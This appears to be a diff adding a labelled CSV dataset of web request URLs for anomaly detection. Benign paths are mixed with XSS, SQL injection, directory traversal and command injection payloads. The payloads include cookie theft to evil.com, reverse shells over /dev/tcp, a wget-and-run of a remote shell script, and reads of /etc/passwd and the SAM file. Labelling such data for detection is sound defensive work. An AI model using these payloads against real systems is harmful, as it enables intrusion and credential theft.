@@ -1,0 +1,1701 @@
+url,attack_type,is_anomaly
+/profile?bio=';alert(1)//,XSS,1
+/image?src=../../../../../../etc/passwd,Directory Traversal,1
+/api/v1/notifications,Normal,0
+/page?name=<script>alert(1)</script>,XSS,1
+/view?file=../../../../etc/passwd,Directory Traversal,1
+/search?q=<script>document.location='http://evil.com?c='+document.cookie</script>,XSS,1
+/files/list,Normal,0
+/files/download?name=report.pdf,Normal,0
+/assets/main.css,Normal,0
+/api/v1/products?page=1&limit=20,Normal,0
+/profile/settings,Normal,0
+/api/data?id=10,Normal,0
+/api/data?id=7,Normal,0
+/upload,Normal,0
+/api/users,Normal,0
+/comment?text=<script>fetch('http://attacker.com?data='+document.cookie)</script>,XSS,1
+/api/read?path=../../etc/hosts,Directory Traversal,1
+/files/list,Normal,0
+/api/users?page=1&limit=20,Normal,0
+/about,Normal,0
+/api/users,Normal,0
+/api/v1/products?page=1&limit=20,Normal,0
+/metrics,Normal,0
+/api/tags,Normal,0
+/api/v1/products?category=electronics,Normal,0
+/contact,Normal,0
+/api/v1/reports?year=2023&format=pdf,Normal,0
+/api/tags,Normal,0
+/contact,Normal,0
+/api/users?page=1&limit=20,Normal,0
+/files/list,Normal,0
+/search?q=reports,Normal,0
+/assets/app.js,Normal,0
+/api/users,Normal,0
+/dashboard,Normal,0
+/files/list,Normal,0
+/api/data?id=42,Normal,0
+"/api/data?id=1 AND 1=CONVERT(int, (SELECT TOP 1 name FROM sysobjects))",SQL Injection,1
+/assets/app.js,Normal,0
+/dashboard,Normal,0
+/assets/app.js,Normal,0
+/home,Normal,0
+/contact,Normal,0
+/files/download?name=report.pdf,Normal,0
+/upload,Normal,0
+/metrics,Normal,0
+/assets/app.js,Normal,0
+/health,Normal,0
+/assets/main.css,Normal,0
+/api/data?id=10,Normal,0
+/assets/main.css,Normal,0
+/api/v1/products?page=1&limit=20,Normal,0
+/health,Normal,0
+/assets/app.js,Normal,0
+/robots.txt,Normal,0
+/contact,Normal,0
+/api/v1/products?page=1&limit=20,Normal,0
+/profile/settings?section=security,Normal,0
+/settings/privacy,Normal,0
+/search?q=reports,Normal,0
+/api/data?id=10,Normal,0
+/api/v1/notifications,Normal,0
+/search?q=reports,Normal,0
+/home,Normal,0
+/register,Normal,0
+/favicon.ico,Normal,0
+/about,Normal,0
+/user/profile?tab=settings,Normal,0
+/user/profile?tab=settings,Normal,0
+/metrics,Normal,0
+/api/data?id=7,Normal,0
+/api/v1/orders,Normal,0
+/register,Normal,0
+/<img src=x onerror=alert(1)>,XSS,1
+/api/v1/reports?year=2024,Normal,0
+/files/download?name=report.pdf,Normal,0
+/search?q=hello,Normal,0
+/favicon.ico,Normal,0
+/search?q=user+management,Normal,0
+/settings/privacy,Normal,0
+/favicon.ico,Normal,0
+/home,Normal,0
+/assets/app.js,Normal,0
+/search?q=hello,Normal,0
+/api/v1/products?category=electronics,Normal,0
+/settings/account,Normal,0
+/login,Normal,0
+/assets/app.js,Normal,0
+/api/v1/notifications,Normal,0
+/assets/app.js,Normal,0
+/user/profile?tab=settings,Normal,0
+/profile/settings?section=security,Normal,0
+/favicon.ico,Normal,0
+/logout,Normal,0
+/api/data?id=7,Normal,0
+/upload,Normal,0
+/api/data?id=10,Normal,0
+/api/v1/products?page=1&limit=20,Normal,0
+/contact,Normal,0
+/files?path=%2e%2e%2f%2e%2e%2fetc%2fpasswd,Directory Traversal,1
+/search?q=user+management,Normal,0
+/settings/account,Normal,0
+/api/data?id=10,Normal,0
+/robots.txt,Normal,0
+/api/v1/reports?year=2024,Normal,0
+/search?q=user+management,Normal,0
+/logout,Normal,0
+/upload,Normal,0
+/api/data?id=10,Normal,0
+/logout,Normal,0
+/api/users?page=2,Normal,0
+/metrics,Normal,0
+/about,Normal,0
+/user/profile?tab=settings,Normal,0
+/api/v1/orders?status=pending,Normal,0
+/search?q=user+management,Normal,0
+/search?q=user+management,Normal,0
+/home,Normal,0
+/metrics,Normal,0
+/home,Normal,0
+/api/data?id=10,Normal,0
+/health,Normal,0
+/profile/settings?section=security,Normal,0
+/settings/account,Normal,0
+/api/data?id=42,Normal,0
+/api/users?page=2,Normal,0
+/upload,Normal,0
+/upload,Normal,0
+/api/v1/reports?year=2023&format=pdf,Normal,0
+/dashboard?tab=overview,Normal,0
+/logout,Normal,0
+/favicon.ico,Normal,0
+/search?q=user+management,Normal,0
+/contact,Normal,0
+/dashboard?tab=overview,Normal,0
+/files?path=/proc/self/environ,Directory Traversal,1
+/login,Normal,0
+/settings/account,Normal,0
+/user/profile?tab=settings,Normal,0
+/about,Normal,0
+/login?username=' OR 1=1--&password=x,SQL Injection,1
+/api/exec?cmd=id;whoami,Command Injection,1
+/favicon.ico,Normal,0
+/login,Normal,0
+/metrics,Normal,0
+/api/v1/reports?year=2023&format=pdf,Normal,0
+/register,Normal,0
+/settings/account,Normal,0
+/settings/privacy,Normal,0
+/api/users?page=2,Normal,0
+/dashboard?tab=overview,Normal,0
+/page?name=%3Cscript%3Ealert(1)%3C%2Fscript%3E,XSS,1
+/api/v1/notifications,Normal,0
+/contact,Normal,0
+/contact,Normal,0
+/metrics,Normal,0
+/api/data?id=7,Normal,0
+/metrics,Normal,0
+/api/data?id=1' OR '1'='1,SQL Injection,1
+/dashboard?tab=overview,Normal,0
+"/ping?host=;python -c 'import os;os.system(""id"")'",Command Injection,1
+/api/users?page=2,Normal,0
+/login,Normal,0
+/logout,Normal,0
+/about,Normal,0
+/metrics,Normal,0
+/metrics,Normal,0
+/api/products?category=1 OR 1=1,SQL Injection,1
+/profile/settings?section=security,Normal,0
+/settings/privacy,Normal,0
+/robots.txt,Normal,0
+/api/products?category=1 OR 1=1,SQL Injection,1
+/login,Normal,0
+/api/v1/reports?year=2023&format=pdf,Normal,0
+/api/v1/notifications,Normal,0
+/dashboard?tab=overview,Normal,0
+/logout,Normal,0
+/user/profile?tab=settings,Normal,0
+/api/users?page=2,Normal,0
+/api/categories,Normal,0
+/metrics,Normal,0
+/profile/settings?section=security,Normal,0
+/metrics,Normal,0
+/user/profile?tab=settings,Normal,0
+/api/data?id=42,Normal,0
+/api/categories,Normal,0
+/settings/account,Normal,0
+/api?input=;/bin/bash -c 'bash -i >& /dev/tcp/attacker.com/4444 0>&1',Command Injection,1
+/user/profile?tab=settings,Normal,0
+/assets/main.css,Normal,0
+/metrics,Normal,0
+/settings/account,Normal,0
+/api/v1/products?page=1&limit=20,Normal,0
+/api/v1/products?category=electronics,Normal,0
+/api/categories,Normal,0
+/api/v1/products?category=electronics,Normal,0
+/robots.txt,Normal,0
+/upload,Normal,0
+/search?q=user+management,Normal,0
+/home,Normal,0
+/api/v1/orders?status=pending,Normal,0
+/profile/settings,Normal,0
+/files/list,Normal,0
+/files?path=%2e%2e%2f%2e%2e%2fetc%2fpasswd,Directory Traversal,1
+/health,Normal,0
+/api/v1/products?page=1&limit=20,Normal,0
+/api/v1/notifications,Normal,0
+/api/tags,Normal,0
+/dashboard,Normal,0
+/upload,Normal,0
+/search?q=reports,Normal,0
+/api/v1/products?page=1&limit=20,Normal,0
+/login,Normal,0
+/api/v1/orders?status=pending,Normal,0
+/contact,Normal,0
+/upload,Normal,0
+/favicon.ico,Normal,0
+/dashboard?tab=overview,Normal,0
+/assets/app.js,Normal,0
+/contact,Normal,0
+/upload,Normal,0
+/<img src=x onerror=alert(1)>,XSS,1
+/files/download?name=report.pdf,Normal,0
+/assets/app.js,Normal,0
+/api/users,Normal,0
+"/api/users?id=1 UNION SELECT null,null,null--",SQL Injection,1
+/api/data?id=10,Normal,0
+/upload,Normal,0
+/api/tags,Normal,0
+/robots.txt,Normal,0
+/login,Normal,0
+/api/v1/orders,Normal,0
+/register,Normal,0
+/api/v1/notifications,Normal,0
+/assets/app.js,Normal,0
+/api/users,Normal,0
+/files?path=/proc/self/environ,Directory Traversal,1
+/about,Normal,0
+/search?q=hello,Normal,0
+/favicon.ico,Normal,0
+/api/users?page=2,Normal,0
+/api/users?page=1&limit=20,Normal,0
+/api/v1/reports?year=2024,Normal,0
+/api/tags,Normal,0
+/contact,Normal,0
+/profile/settings?section=security,Normal,0
+/api/users?page=2,Normal,0
+/upload,Normal,0
+/api/v1/orders?status=pending,Normal,0
+/api/categories,Normal,0
+/assets/app.js,Normal,0
+/upload,Normal,0
+/image?src=../../../../../../etc/passwd,Directory Traversal,1
+/files/list,Normal,0
+/search?q=reports,Normal,0
+/upload,Normal,0
+/settings/privacy,Normal,0
+/logout,Normal,0
+/api/tags,Normal,0
+/api/v1/notifications,Normal,0
+/upload,Normal,0
+/api/v1/reports?year=2023&format=pdf,Normal,0
+/search?q=hello,Normal,0
+/dashboard,Normal,0
+/search?q=hello,Normal,0
+/api/v1/notifications,Normal,0
+/profile/settings,Normal,0
+/upload,Normal,0
+/search?q=hello,Normal,0
+/files/download?name=report.pdf,Normal,0
+/api/v1/reports?year=2024,Normal,0
+/search?q=reports,Normal,0
+/dashboard,Normal,0
+/robots.txt,Normal,0
+/profile?id=1' HAVING 1=1--,SQL Injection,1
+/files/download?name=report.pdf,Normal,0
+/metrics,Normal,0
+/robots.txt,Normal,0
+/assets/main.css,Normal,0
+/api/v1/orders?status=pending,Normal,0
+/api/data?id=10,Normal,0
+/files/list,Normal,0
+/api/v1/reports?year=2023&format=pdf,Normal,0
+/assets/main.css,Normal,0
+/api/users,Normal,0
+/profile?id=1' HAVING 1=1--,SQL Injection,1
+/home,Normal,0
+/api/v1/orders,Normal,0
+/assets/main.css,Normal,0
+/robots.txt,Normal,0
+/api/v1/reports?year=2023&format=pdf,Normal,0
+/api/v1/products?page=1&limit=20,Normal,0
+/ping?host=127.0.0.1 | bash -i >& /dev/tcp/10.0.0.1/4444 0>&1,Command Injection,1
+/home,Normal,0
+/api/v1/orders?status=pending,Normal,0
+/api/data?id=42,Normal,0
+/user/profile?tab=settings,Normal,0
+/assets/main.css,Normal,0
+/page?name=<ScRiPt>alert(1)</ScRiPt>,XSS,1
+/api/v1/reports?year=2024,Normal,0
+/search?q=hello,Normal,0
+/register,Normal,0
+/api/v1/products?category=electronics,Normal,0
+/api/v1/notifications,Normal,0
+/api/v1/reports?year=2024,Normal,0
+/api/users,Normal,0
+/contact,Normal,0
+/api/v1/products?page=1&limit=20,Normal,0
+/api/v1/products?page=1&limit=20,Normal,0
+/settings/account,Normal,0
+/api/v1/orders,Normal,0
+/api/v1/notifications,Normal,0
+/api/v1/orders,Normal,0
+/register,Normal,0
+/api/v1/reports?year=2023&format=pdf,Normal,0
+/assets/app.js,Normal,0
+/user/profile?tab=settings,Normal,0
+/dashboard?tab=overview,Normal,0
+/api/v1/orders?status=pending,Normal,0
+/api/users?page=2,Normal,0
+/settings/account,Normal,0
+/settings/privacy,Normal,0
+/api/v1/products?page=1&limit=20,Normal,0
+/api/data?id=7,Normal,0
+/about,Normal,0
+/settings/privacy,Normal,0
+/files/list,Normal,0
+/api/v1/reports?year=2024,Normal,0
+/api?input=;/bin/bash -c 'bash -i >& /dev/tcp/attacker.com/4444 0>&1',Command Injection,1
+/metrics,Normal,0
+/upload,Normal,0
+/profile/settings,Normal,0
+/settings/privacy,Normal,0
+/files/download?name=report.pdf,Normal,0
+/robots.txt,Normal,0
+/api/v1/reports?year=2024,Normal,0
+/about,Normal,0
+/user/profile?tab=settings,Normal,0
+/dashboard?tab=overview,Normal,0
+/api/data?id=7,Normal,0
+/dashboard,Normal,0
+/api/users?page=2,Normal,0
+/api/v1/notifications,Normal,0
+/api/tags,Normal,0
+/favicon.ico,Normal,0
+/dashboard?tab=overview,Normal,0
+/metrics,Normal,0
+/settings/account,Normal,0
+/api/v1/products?page=1&limit=20,Normal,0
+/about,Normal,0
+/home,Normal,0
+/page?msg=<iframe src=javascript:alert(1)>,XSS,1
+/files?path=%2e%2e%2f%2e%2e%2fetc%2fpasswd,Directory Traversal,1
+/settings/account,Normal,0
+/api/v1/products?page=1&limit=20,Normal,0
+/api/data?id=1' OR '1'='1,SQL Injection,1
+/api/users,Normal,0
+/download?name=..%2F..%2Fetc%2Fpasswd,Directory Traversal,1
+/search?q=reports,Normal,0
+/api/categories,Normal,0
+/logout,Normal,0
+/download?file=..\..\windows\system32\config\sam,Directory Traversal,1
+/dashboard,Normal,0
+/api/v1/products?category=electronics,Normal,0
+/logout,Normal,0
+/api/data?id=42,Normal,0
+/search?q=reports,Normal,0
+/api/v1/orders,Normal,0
+/settings/account,Normal,0
+/metrics,Normal,0
+/api/users,Normal,0
+/robots.txt,Normal,0
+/about,Normal,0
+/api/tags,Normal,0
+/api/v1/products?category=electronics,Normal,0
+/api/v1/orders?status=pending,Normal,0
+/files/list,Normal,0
+"/api/data?id=1 AND 1=CONVERT(int, (SELECT TOP 1 name FROM sysobjects))",SQL Injection,1
+/upload,Normal,0
+/api/users?page=2,Normal,0
+/health,Normal,0
+/logout,Normal,0
+/settings/privacy,Normal,0
+"/api/data?id=1 AND 1=CONVERT(int, (SELECT TOP 1 name FROM sysobjects))",SQL Injection,1
+/api/v1/orders,Normal,0
+/api/v1/orders,Normal,0
+/api/v1/reports?year=2023&format=pdf,Normal,0
+/about,Normal,0
+/settings/privacy,Normal,0
+/api/users?page=2,Normal,0
+/api/v1/orders,Normal,0
+/user/profile?tab=settings,Normal,0
+/search?q=<body onload=alert('XSS')>,XSS,1
+"/redirect?url=data:text/html,<script>alert(1)</script>",XSS,1
+/about,Normal,0
+/api/v1/reports?year=2023&format=pdf,Normal,0
+/assets/main.css,Normal,0
+/home,Normal,0
+/api/data?id=7,Normal,0
+/contact,Normal,0
+/api/v1/reports?year=2024,Normal,0
+/api/v1/products?page=1&limit=20,Normal,0
+/api?file=%252e%252e%252fetc%252fpasswd,Directory Traversal,1
+/profile/settings,Normal,0
+/run?cmd=$(cat /etc/passwd),Command Injection,1
+/api/tags,Normal,0
+/api/tags,Normal,0
+/files/download?name=report.pdf,Normal,0
+/assets/app.js,Normal,0
+/api/users?page=1&limit=20,Normal,0
+/api/v1/orders,Normal,0
+/files/list,Normal,0
+/api/data?id=10,Normal,0
+/api/data?id=10,Normal,0
+/api/data?id=7,Normal,0
+/user/profile?tab=settings,Normal,0
+/upload,Normal,0
+/api/v1/products?category=electronics,Normal,0
+/register,Normal,0
+/register,Normal,0
+/api/v1/reports?year=2024,Normal,0
+/contact,Normal,0
+/dashboard,Normal,0
+/login,Normal,0
+/files/list,Normal,0
+/api/v1/products?page=1&limit=20,Normal,0
+/api/v1/orders?status=pending,Normal,0
+/home,Normal,0
+/robots.txt,Normal,0
+/search?q=user+management,Normal,0
+/search?q=<script>document.location='http://evil.com?c='+document.cookie</script>,XSS,1
+/settings/privacy,Normal,0
+/home,Normal,0
+/assets/app.js,Normal,0
+/api/v1/reports?year=2023&format=pdf,Normal,0
+/settings/privacy,Normal,0
+/dashboard?tab=overview,Normal,0
+/api/users,Normal,0
+/files/list,Normal,0
+/search?q=reports,Normal,0
+/user/profile?tab=settings,Normal,0
+/robots.txt,Normal,0
+/api/tags,Normal,0
+/api/v1/products?page=1&limit=20,Normal,0
+/api/data?id=42,Normal,0
+/api/v1/products?category=electronics,Normal,0
+/page?redirect=javascript:alert(document.cookie),XSS,1
+/api/v1/reports?year=2024,Normal,0
+/settings/account,Normal,0
+/api/categories,Normal,0
+/robots.txt,Normal,0
+/api/tags,Normal,0
+/api/v1/orders,Normal,0
+/api/data?id=10,Normal,0
+/static?resource=../../etc/crontab,Directory Traversal,1
+/api?input=;wget http://evil.com/shell.sh -O /tmp/shell.sh;bash /tmp/shell.sh,Command Injection,1
+/api/v1/products?page=1&limit=20,Normal,0
+/search?q=reports,Normal,0
+/contact,Normal,0
+/assets/app.js,Normal,0
+/api/users,Normal,0
+/image?src=../../../../../../etc/passwd,Directory Traversal,1
+/profile/settings?section=security,Normal,0
+/api/v1/reports?year=2023&format=pdf,Normal,0
+/robots.txt,Normal,0
+/settings/account,Normal,0
+/login,Normal,0
+/api/v1/products?page=1&limit=20,Normal,0
+/home,Normal,0
+/profile/settings?section=security,Normal,0
+/logout,Normal,0
+/api/v1/orders,Normal,0
+/api/v1/reports?year=2024,Normal,0
+/dashboard?tab=overview,Normal,0
+/register,Normal,0
+/settings/privacy,Normal,0
+/metrics,Normal,0
+/register,Normal,0
+/login?username=' OR 1=1--&password=x,SQL Injection,1
+/favicon.ico,Normal,0
+/user/profile?tab=settings,Normal,0
+/profile/settings,Normal,0
+/search?q=hello,Normal,0
+/api/data?id=7,Normal,0
+/logout,Normal,0
+/search?q=reports,Normal,0
+/api/v1/reports?year=2024,Normal,0
+/user/profile?tab=settings,Normal,0
+/files/list,Normal,0
+/settings/privacy,Normal,0
+/logout,Normal,0
+/api/v1/reports?year=2023&format=pdf,Normal,0
+/files?path=%2e%2e%2f%2e%2e%2fetc%2fpasswd,Directory Traversal,1
+/api/data?id=10,Normal,0
+/api/v1/notifications,Normal,0
+/search?q=<body onload=alert('XSS')>,XSS,1
+/api/v1/orders?status=pending,Normal,0
+"/api/users?id=1 UNION SELECT null,null,null--",SQL Injection,1
+/assets/main.css,Normal,0
+/api/v1/products?category=electronics,Normal,0
+/api?input=;/bin/bash -c 'bash -i >& /dev/tcp/attacker.com/4444 0>&1',Command Injection,1
+/api/v1/products?category=electronics,Normal,0
+/profile/settings,Normal,0
+/api/users,Normal,0
+/api/v1/reports?year=2024,Normal,0
+/robots.txt,Normal,0
+/robots.txt,Normal,0
+/api/v1/reports?year=2024,Normal,0
+/assets/main.css,Normal,0
+/dashboard?tab=overview,Normal,0
+/cmd?exec=bash+-c+ls,Command Injection,1
+/search?q=hello,Normal,0
+/about,Normal,0
+/api/v1/products?page=1&limit=20,Normal,0
+/api?file=%252e%252e%252fetc%252fpasswd,Directory Traversal,1
+/contact,Normal,0
+/api/users,Normal,0
+/home,Normal,0
+/search?q=user+management,Normal,0
+/upload,Normal,0
+/search?q=user+management,Normal,0
+/search?q=user+management,Normal,0
+/home,Normal,0
+/api/categories,Normal,0
+/search?q=reports,Normal,0
+/profile/settings?section=security,Normal,0
+/search?q=reports,Normal,0
+/about,Normal,0
+/search?q=reports,Normal,0
+/register,Normal,0
+/register,Normal,0
+/api/v1/reports?year=2023&format=pdf,Normal,0
+/user/profile?tab=settings,Normal,0
+/about,Normal,0
+/api/data?id=42,Normal,0
+/upload,Normal,0
+/search?q=reports,Normal,0
+/api/users,Normal,0
+/files?path=/proc/self/environ,Directory Traversal,1
+/api/data?id=7,Normal,0
+/contact,Normal,0
+/settings/privacy,Normal,0
+/metrics,Normal,0
+/robots.txt,Normal,0
+/assets/main.css,Normal,0
+/assets/main.css,Normal,0
+/favicon.ico,Normal,0
+/profile/settings?section=security,Normal,0
+/robots.txt,Normal,0
+/page?msg=<iframe src=javascript:alert(1)>,XSS,1
+/favicon.ico,Normal,0
+/api/v1/orders?status=pending,Normal,0
+/login?username=' OR 1=1--&password=x,SQL Injection,1
+/login?username=' OR 1=1--&password=x,SQL Injection,1
+/api/tags,Normal,0
+/api/users?page=1&limit=20,Normal,0
+/assets/app.js,Normal,0
+/profile?bio=';alert(1)//,XSS,1
+/api/v1/products?page=1&limit=20,Normal,0
+/profile/settings,Normal,0
+/tool?host=127.0.0.1&&cat /etc/passwd,Command Injection,1
+/home,Normal,0
+/metrics,Normal,0
+/home,Normal,0
+/login,Normal,0
+/api/v1/products?category=electronics,Normal,0
+/health,Normal,0
+/api/v1/products?page=1&limit=20,Normal,0
+/api/users?page=1&limit=20,Normal,0
+/search?q=hello,Normal,0
+/health,Normal,0
+/profile/settings,Normal,0
+/logout,Normal,0
+/api/users,Normal,0
+/assets/main.css,Normal,0
+/comment?text=<script>fetch('http://attacker.com?data='+document.cookie)</script>,XSS,1
+/profile/settings,Normal,0
+/api?file=%252e%252e%252fetc%252fpasswd,Directory Traversal,1
+/logout,Normal,0
+/api/v1/products?category=electronics,Normal,0
+/health,Normal,0
+/search?q=user+management,Normal,0
+/settings/account,Normal,0
+/api/users?page=1&limit=20,Normal,0
+/api/users,Normal,0
+/api/tags,Normal,0
+/files/list,Normal,0
+/search?q=<script>document.location='http://evil.com?c='+document.cookie</script>,XSS,1
+/api/v1/reports?year=2024,Normal,0
+/api/users,Normal,0
+/upload,Normal,0
+/contact,Normal,0
+/register,Normal,0
+/settings/account,Normal,0
+/upload,Normal,0
+/dashboard,Normal,0
+/register,Normal,0
+/profile/settings?section=security,Normal,0
+/api/data?id=1' OR '1'='1,SQL Injection,1
+/login,Normal,0
+/dashboard?tab=overview,Normal,0
+/profile?name=<svg onload=alert(1)>,XSS,1
+/logout,Normal,0
+/register,Normal,0
+/api/exec?cmd=id;whoami,Command Injection,1
+/api/data?id=10,Normal,0
+/api?callback=<script>alert(1)</script>,XSS,1
+/search?q=reports,Normal,0
+/settings/privacy,Normal,0
+/ping?host=127.0.0.1 | bash -i >& /dev/tcp/10.0.0.1/4444 0>&1,Command Injection,1
+/login,Normal,0
+/api/v1/reports?year=2023&format=pdf,Normal,0
+/favicon.ico,Normal,0
+/logout,Normal,0
+/assets/app.js,Normal,0
+/static?resource=../../etc/crontab,Directory Traversal,1
+/health,Normal,0
+/files/list,Normal,0
+/api/v1/products?page=1&limit=20,Normal,0
+/health,Normal,0
+/dashboard,Normal,0
+/assets/app.js,Normal,0
+/api/data?id=42,Normal,0
+/settings/account,Normal,0
+/api/v1/reports?year=2024,Normal,0
+/api/data?id=7,Normal,0
+/page?msg=<iframe src=javascript:alert(1)>,XSS,1
+/metrics,Normal,0
+/api?file=%252e%252e%252fetc%252fpasswd,Directory Traversal,1
+/favicon.ico,Normal,0
+/files/list,Normal,0
+/search?q=user+management,Normal,0
+/api/categories,Normal,0
+/settings/privacy,Normal,0
+/profile/settings?section=security,Normal,0
+/settings/account,Normal,0
+/assets/main.css,Normal,0
+/home,Normal,0
+/files/download?name=report.pdf,Normal,0
+/contact,Normal,0
+/metrics,Normal,0
+/api/v1/notifications,Normal,0
+/register,Normal,0
+/assets/main.css,Normal,0
+/api/v1/products?category=electronics,Normal,0
+/contact,Normal,0
+/api/v1/notifications,Normal,0
+/logout,Normal,0
+/api/users?page=2,Normal,0
+/api/v1/products?category=electronics,Normal,0
+/assets/app.js,Normal,0
+/logout,Normal,0
+/api?callback=<script>alert(1)</script>,XSS,1
+/profile/settings,Normal,0
+/api/v1/orders?status=pending,Normal,0
+/logout,Normal,0
+/profile?bio=';alert(1)//,XSS,1
+/static?resource=../../etc/crontab,Directory Traversal,1
+/register,Normal,0
+/user/profile?tab=settings,Normal,0
+/api/data?id=10,Normal,0
+/register,Normal,0
+/assets/app.js,Normal,0
+/api/v1/orders?status=pending,Normal,0
+/ping?host=127.0.0.1 | bash -i >& /dev/tcp/10.0.0.1/4444 0>&1,Command Injection,1
+/api/tags,Normal,0
+/assets/main.css,Normal,0
+/api/data?id=42,Normal,0
+/api/data?id=10,Normal,0
+/search?q=reports,Normal,0
+/files/download?name=report.pdf,Normal,0
+/api/v1/products?category=electronics,Normal,0
+/assets/main.css,Normal,0
+/api/v1/reports?year=2023&format=pdf,Normal,0
+/profile/settings,Normal,0
+/upload,Normal,0
+/metrics,Normal,0
+/api/v1/orders?status=pending,Normal,0
+/api/data?id=10,Normal,0
+/contact,Normal,0
+/profile/settings?section=security,Normal,0
+/settings/privacy,Normal,0
+/api/tags,Normal,0
+/api/users?page=1&limit=20,Normal,0
+/api/data?id=7,Normal,0
+/home,Normal,0
+/dashboard?tab=overview,Normal,0
+/search?q=reports,Normal,0
+/api/v1/products?category=electronics,Normal,0
+/settings/account,Normal,0
+/health,Normal,0
+/files/list,Normal,0
+/search?q=user+management,Normal,0
+/api/v1/products?category=electronics,Normal,0
+/api?input=;wget http://evil.com/shell.sh -O /tmp/shell.sh;bash /tmp/shell.sh,Command Injection,1
+/api/v1/reports?year=2024,Normal,0
+/api/v1/products?category=electronics,Normal,0
+/api/users?page=2,Normal,0
+/api/data?id=10,Normal,0
+/upload,Normal,0
+/search?q=reports,Normal,0
+/api/users,Normal,0
+/search?q=<img src=1 onerror=alert(1)>,XSS,1
+/settings/account,Normal,0
+/api/v1/orders?status=pending,Normal,0
+/api/data?id=7,Normal,0
+/api/users,Normal,0
+/download?file=../../etc/passwd,Directory Traversal,1
+/robots.txt,Normal,0
+/upload,Normal,0
+/page?include=../../config.php,Directory Traversal,1
+/api/data?id=7,Normal,0
+/assets/app.js,Normal,0
+/dashboard,Normal,0
+/search?q=user+management,Normal,0
+/logout,Normal,0
+/about,Normal,0
+/api/v1/reports?year=2023&format=pdf,Normal,0
+/robots.txt,Normal,0
+/contact,Normal,0
+/settings/privacy,Normal,0
+/api/v1/products?category=electronics,Normal,0
+/logout,Normal,0
+/api/v1/orders?status=pending,Normal,0
+/api/users?page=1&limit=20,Normal,0
+/profile/settings?section=security,Normal,0
+/robots.txt,Normal,0
+/dashboard?tab=overview,Normal,0
+/metrics,Normal,0
+/api/v1/reports?year=2023&format=pdf,Normal,0
+/api/v1/reports?year=2024,Normal,0
+/user/profile?tab=settings,Normal,0
+/home,Normal,0
+/api/v1/reports?year=2024,Normal,0
+/metrics,Normal,0
+/settings/account,Normal,0
+/health,Normal,0
+/api/v1/products?page=1&limit=20,Normal,0
+/metrics,Normal,0
+/api/tags,Normal,0
+/health,Normal,0
+/api/data?id=10,Normal,0
+/user/profile?tab=settings,Normal,0
+/home,Normal,0
+/dashboard?tab=overview,Normal,0
+/assets/app.js,Normal,0
+/logout,Normal,0
+/contact,Normal,0
+/api/tags,Normal,0
+/assets/main.css,Normal,0
+/metrics,Normal,0
+/profile/settings?section=security,Normal,0
+/api/read?path=../../etc/hosts,Directory Traversal,1
+/api/categories,Normal,0
+/search?q=reports,Normal,0
+/tool?host=127.0.0.1%3Bls%20-la,Command Injection,1
+/login,Normal,0
+/favicon.ico,Normal,0
+/register,Normal,0
+/api/users?page=2,Normal,0
+/search?q=hello,Normal,0
+/api/v1/products?page=1&limit=20,Normal,0
+/files/list,Normal,0
+/contact,Normal,0
+/dashboard,Normal,0
+/upload,Normal,0
+/api/v1/orders?status=pending,Normal,0
+/home,Normal,0
+/contact,Normal,0
+/api/categories,Normal,0
+/api/v1/products?page=1&limit=20,Normal,0
+/metrics,Normal,0
+/robots.txt,Normal,0
+/settings/privacy,Normal,0
+/api?callback=<script>alert(1)</script>,XSS,1
+/health,Normal,0
+/api/v1/orders?status=pending,Normal,0
+/register,Normal,0
+/api/exec?cmd=id;whoami,Command Injection,1
+/api/v1/products?page=1&limit=20,Normal,0
+/profile/settings,Normal,0
+/api/users,Normal,0
+/search?q=user+management,Normal,0
+/user/profile?tab=settings,Normal,0
+/api/v1/products?page=1&limit=20,Normal,0
+/settings/privacy,Normal,0
+/user/profile?tab=settings,Normal,0
+/search?q=reports,Normal,0
+/api/v1/products?page=1&limit=20,Normal,0
+/api/users?page=1&limit=20,Normal,0
+/search?q=user+management,Normal,0
+/api/v1/products?category=electronics,Normal,0
+/dashboard,Normal,0
+/search?q=user+management,Normal,0
+"/search?q=UNION SELECT username, password FROM users",SQL Injection,1
+"/search?q=1 UNION SELECT username,password FROM users",SQL Injection,1
+/health,Normal,0
+/exec?cmd=curl http://evil.com/$(whoami),Command Injection,1
+/user/profile?tab=settings,Normal,0
+/settings/privacy,Normal,0
+/api/data?id=42,Normal,0
+/health,Normal,0
+/api?callback=<script>alert(1)</script>,XSS,1
+/api/data?id=10,Normal,0
+/search?q=<body onload=alert('XSS')>,XSS,1
+/logout,Normal,0
+/api/data?id=7,Normal,0
+/static?resource=../../etc/crontab,Directory Traversal,1
+/search?q=reports,Normal,0
+/api/v1/products?page=1&limit=20,Normal,0
+/assets/main.css,Normal,0
+/api/v1/orders?status=pending,Normal,0
+/page?include=../../config.php,Directory Traversal,1
+"/search?q=1 UNION SELECT username,password FROM users",SQL Injection,1
+/api/data?id=7,Normal,0
+/register,Normal,0
+/user/profile?tab=settings,Normal,0
+/search?q=hello,Normal,0
+/assets/app.js,Normal,0
+/download?file=..\..\windows\system32\config\sam,Directory Traversal,1
+/favicon.ico,Normal,0
+/user/profile?tab=settings,Normal,0
+/metrics,Normal,0
+/api/v1/products?page=1&limit=20,Normal,0
+/api/data?id=10,Normal,0
+/upload,Normal,0
+/files/download?name=report.pdf,Normal,0
+/search?q=hello,Normal,0
+/search?q=hello,Normal,0
+/search?q=1' ORDER BY 1--,SQL Injection,1
+/search?q=hello,Normal,0
+/api/v1/reports?year=2023&format=pdf,Normal,0
+/api/v1/reports?year=2023&format=pdf,Normal,0
+/metrics,Normal,0
+/api/categories,Normal,0
+/search?q=reports,Normal,0
+/api/v1/orders,Normal,0
+"/ping?host=;python -c 'import os;os.system(""id"")'",Command Injection,1
+/api/v1/products?category=electronics,Normal,0
+/api/categories,Normal,0
+/dashboard,Normal,0
+/api/data?id=10,Normal,0
+/search?q=reports,Normal,0
+/favicon.ico,Normal,0
+/api/data?id=10,Normal,0
+/contact,Normal,0
+/api/data?id=42,Normal,0
+/profile?bio=';alert(1)//,XSS,1
+/api/v1/orders?status=pending,Normal,0
+/profile/settings,Normal,0
+/api?input=;wget http://evil.com/shell.sh -O /tmp/shell.sh;bash /tmp/shell.sh,Command Injection,1
+/api/categories,Normal,0
+/dashboard,Normal,0
+/api/users?page=2,Normal,0
+/api/data?id=42,Normal,0
+/api/tags,Normal,0
+/api/tags,Normal,0
+/health,Normal,0
+/upload,Normal,0
+/login,Normal,0
+/api/v1/notifications,Normal,0
+/api/v1/orders?status=pending,Normal,0
+/api/data?id=7,Normal,0
+/upload,Normal,0
+/logout,Normal,0
+/dashboard?tab=overview,Normal,0
+/profile/settings,Normal,0
+/login?username=' OR 1=1--&password=x,SQL Injection,1
+/search?q=user+management,Normal,0
+/health,Normal,0
+/settings/account,Normal,0
+/assets/main.css,Normal,0
